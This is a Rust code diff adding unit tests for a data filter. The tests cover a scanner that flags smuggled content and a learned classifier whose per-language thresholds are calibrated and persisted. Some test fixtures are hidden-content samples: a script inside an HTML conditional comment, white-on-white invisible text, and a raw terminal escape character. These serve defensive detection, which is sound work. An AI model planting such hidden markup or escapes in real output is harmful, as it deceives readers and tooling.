+        // If smuggle rewords one, the grading falls back to rejecting (safe),
+        // and this test says which prefix moved.
+        use crate::smuggle::SmuggleKind;
+        let evidence = |text: &str, kind: SmuggleKind| -> Vec<String> {
+            crate::smuggle::scan(text, SnippetLanguage::HtmlCss)
+                .into_iter()
+                .filter(|h| h.kind == kind)
+                .map(|h| h.evidence)
+                .collect()
+        };
+        let comment = evidence(
+            "<!--[if lt IE 9]><script src=\"a.js\"></script><![endif]-->\n",
+            SmuggleKind::HiddenMarkup,
+        );
+        assert!(
+            comment
+                .iter()
+                .any(|e| e.starts_with("an HTML comment carries executable code")),
+            "{comment:?}"
+        );
+        let styled = evidence(
+            "<p style=\"color:white;background-color:white\">secret tagline here</p>\n",
+            SmuggleKind::HiddenMarkup,
+        );
+        assert!(
+            styled
+                .iter()
+                .any(|e| e.starts_with("text styled to be invisible: ")),
+            "{styled:?}"
+        );
+        let escape = evidence("<p>safer\u{001B} and</p>\n", SmuggleKind::TerminalEscape);
+        assert!(
+            escape.iter().any(|e| e.starts_with("a lone ESC character")),
+            "{escape:?}"
+        );
+    }
+
+    #[test]
+    fn learned_calibration_holds_every_label_to_its_target() -> anyhow::Result<()> {
+        let rust = SnippetLanguage::Rust;
+        let mut rows: Vec<(String, SnippetLanguage, f64)> = Vec::new();
+        for i in 0..1000u32 {
+            rows.push(("rust".to_string(), rust, f64::from(i) / 1000.0));
+        }
+        // Two labels in one family, both below the floor.
+        for i in 0..400u32 {
+            rows.push((
+                "go".to_string(),
+                SnippetLanguage::C,
+                0.2 + f64::from(i) / 2000.0,
+            ));
+            rows.push(("c".to_string(), SnippetLanguage::C, f64::from(i) / 4000.0));
+        }
+        // A tie at the top cannot carry a label over its target.
+        for _ in 0..300 {
+            rows.push(("python".to_string(), SnippetLanguage::Python, 0.75));
+        }
+        // Too few rows for an operating point.
+        for i in 0..50u32 {
+            rows.push((
+                "php".to_string(),
+                SnippetLanguage::JsTs,
+                f64::from(i) / 50.0,
+            ));
+        }
+        let cal = calibrate_learned_quarantine(&rows, 0.01, 0.5)?;
+        for cell in &cal.evidence {
+            assert!(cell.flagged * 100 <= cell.rows, "{cell:?}");
+        }
+        // Each threshold is the lowest that meets the target (or the floor).
+        let floor_ppm = 500_000u32;
+        for (family, ppm) in &cal.quarantine_ppm {
+            assert!(*ppm >= floor_ppm, "{family}: {ppm}");
+            if *ppm > floor_ppm {
+                let lower = ppm - 1;
+                let over = rows
+                    .iter()
+                    .filter(|(_, f, _)| f.as_str() == family)
+                    .fold(
+                        std::collections::BTreeMap::<&str, Vec<f64>>::new(),
+                        |mut m, (l, _, s)| {
+                            m.entry(l.as_str()).or_default().push(*s);
+                            m
+                        },
+                    )
+                    .values()
+                    .any(|scores| learned_flags(scores, lower) * 100 > scores.len());
+                assert!(over, "{family}: {lower} also meets the target");
+            }
+        }
+        assert_eq!(
+            cal.quarantine_ppm.get(SnippetLanguage::C.as_str()),
+            Some(&floor_ppm)
+        );
+        assert_eq!(
+            cal.quarantine_ppm.get(SnippetLanguage::Python.as_str()),
+            Some(&750_001)
+        );
+        assert!(cal
+            .quarantine_ppm
+            .get(rust.as_str())
+            .is_some_and(|t| (989_000..=989_001).contains(t)));
+        assert!(cal.off.contains_key(SnippetLanguage::JsTs.as_str()));
+        assert!(!cal
+            .quarantine_ppm
+            .contains_key(SnippetLanguage::JsTs.as_str()));
+        // Out-of-range inputs are refused, not clamped.
+        assert!(calibrate_learned_quarantine(&rows, 1.0, 0.5).is_err());
+        assert!(calibrate_learned_quarantine(&rows, 0.01, 0.0).is_err());
+        assert!(calibrate_learned_quarantine(&[("x".to_string(), rust, 1.5)], 0.01, 0.5).is_err());
+        // The profile carries the points and says where they came from, and
+        // survives the disk.
+        let policy = MixingPolicy::default().with_learned_calibration(&cal, "synthetic test rows");
+        assert_eq!(policy.learned_quarantine_ppm, cal.quarantine_ppm);
+        assert!(
+            policy.provenance.contains("synthetic test rows"),
+            "{}",
+            policy.provenance
+        );
+        let path = std::env::temp_dir().join(format!(
+            "learned-policy-{}-{:?}.json",
+            std::process::id(),
+            std::thread::current().id()
+        ));
+        policy.save(&path).context("save")?;
+        assert_eq!(MixingPolicy::load(&path).context("load")?, policy);
+        for bad in [
+            "{\"learned_quarantine_ppm\":{\"klingon\":500000}}",
+            "{\"learned_quarantine_ppm\":{\"rust\":0}}",
+            "{\"learned_quarantine_ppm\":{\"rust\":1000001}}",
+        ] {
+            std::fs::write(&path, bad).context("write")?;
+            assert!(MixingPolicy::load(&path).is_err(), "{bad}");
+        }
+        std::fs::remove_file(&path).context("remove")?;
+        // An unprofiled policy still writes exactly as before.
+        let plain = serde_json::to_string(&MixingPolicy::default())?;
+        assert!(!plain.contains("learned_quarantine_ppm"), "{plain}");
+        Ok(())
+    }
+
+    #[test]
+    fn the_learned_layer_runs_at_each_familys_calibrated_point() -> anyhow::Result<()> {
+        // A model that scores every row 0.5 (zero weights, zero bias).
+        let config = crate::mlcheat::MlCheatConfig {
+            hash_bits: 12,
+            ..crate::mlcheat::MlCheatConfig::trace()
+        };
+        let model = crate::mlcheat::MlCheatModel::constant(config, 0.0)?;
+        let rust = "fn add(a: i32, b: i32) -> i32 {\n    a + b\n}\n";
+        let python = "def add(a, b):\n    return a + b\n";
+        let c = "int add(int a, int b) {\n    return a + b;\n}\n";
+        let mut policy = MixingPolicy::default();
+        policy
+            .learned_quarantine_ppm
+            .insert(SnippetLanguage::Rust.as_str().to_string(), 400_000);
+        policy
+            .learned_quarantine_ppm
+            .insert(SnippetLanguage::Python.as_str().to_string(), 600_000);
+        let gate = CheatGate {
+            policy,
+            learned: Some((model.clone(), 0.1)),
+        };
+        let verdict = |gate: &CheatGate, text: &str, label: &str, summary: &mut ScanSummary| {
+            gate.inspect_named(Some(""), text, Some(label), summary)
+        };
+        let mut summary = ScanSummary::default();
+        assert_eq!(
+            verdict(&gate, rust, "rust", &mut summary),
+            vec![LEARNED_REJECT.to_string()]
+        );
+        assert!(verdict(&gate, python, "python", &mut summary).is_empty());
+        // C is not named: the layer is off there and does not even score it.
+        assert!(verdict(&gate, c, "c", &mut summary).is_empty());
+        let stats = summary.learned.clone().context("the layer ran")?;
+        assert_eq!((stats.scored, stats.dropped), (2, 1));
+        assert_eq!(stats.quarantine_ppm.len(), 2);
+        // What calibration is fed: the family and score of rows the patterns keep.
+        let reading = gate
+            .learned_reading_named(Some(""), rust, Some("rust"))
+            .context("a clean row is scored")?;
+        assert_eq!(reading.0, SnippetLanguage::Rust);
+        assert!((reading.1 - 0.5).abs() < 1e-12);
+        let skipped = "import pytest\n\n@pytest.mark.skip\ndef test_unicode():\n    assert normalize('x') == 'x'\n";
+        assert!(gate
+            .learned_reading_named(Some(""), skipped, Some("python"))
+            .is_none());
+        // Without a profile the gate's own threshold applies everywhere.
+        let unprofiled = CheatGate::with_learned(model, 0.1);
+        let mut summary = ScanSummary::default();
+        assert_eq!(
+            verdict(&unprofiled, c, "c", &mut summary),
+            vec![LEARNED_REJECT.to_string()]
+        );
+        Ok(())
+    }
+
     #[test]
     fn the_refusal_reports_learned_drops_of_rows_scored() {
         let summary = ScanSummary {
@@ -21293,6 +22139,7 @@ mod snippet_tests {
                 dropped: 10,
                 threshold: 0.5,
                 max_score: 0.9,
+                ..LearnedStats::default()
             }),
             ..ScanSummary::default()
         };
